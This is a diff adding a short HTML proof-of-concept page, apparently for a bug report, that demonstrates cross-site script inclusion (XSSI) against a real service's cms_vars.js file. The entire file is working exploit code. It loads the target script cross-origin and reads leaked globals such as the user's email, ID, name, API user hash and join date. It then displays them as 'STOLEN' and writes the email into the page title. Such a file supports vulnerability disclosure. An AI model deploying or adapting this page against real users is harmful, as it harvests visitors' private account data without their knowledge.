@@ -1,0 +1,23 @@
+<!doctype html><html><head><meta charset="utf-8"><title>XSSI PoC</title></head><body>
+<h1>cms_vars.js XSSI PoC</h1>
+<pre id="out">loading...</pre>
+<script>
+window.addEventListener('error', function(e){ document.getElementById('out').textContent = 'SCRIPT LOAD ERROR: '+e.message; }, true);
+var s=document.createElement('script');
+s.src='https://goshippo.com/js/cms_vars.js?x='+Math.random();
+s.onload=function(){
+  var o={user_email:(typeof user_email!=='undefined')?user_email:null,
+         user_id:(typeof user_id!=='undefined')?user_id:null,
+         user_first_name:(typeof user_first_name!=='undefined')?user_first_name:null,
+         user_last_name:(typeof user_last_name!=='undefined')?user_last_name:null,
+         user_exists:(typeof user_exists!=='undefined')?user_exists:null,
+         apiuser_user_hash:(typeof apiuser_user_hash!=='undefined')?apiuser_user_hash:null,
+         user_date_joined:(typeof user_date_joined!=='undefined')?user_date_joined:null,
+         is_delegating:(typeof is_delegating!=='undefined')?is_delegating:null};
+  document.getElementById('out').textContent='STOLEN: '+JSON.stringify(o,null,1);
+  document.title='STOLEN '+o.user_email;
+};
+s.onerror=function(){document.getElementById('out').textContent='SCRIPT onerror (blocked)';};
+document.head.appendChild(s);
+</script>
+</body></html>
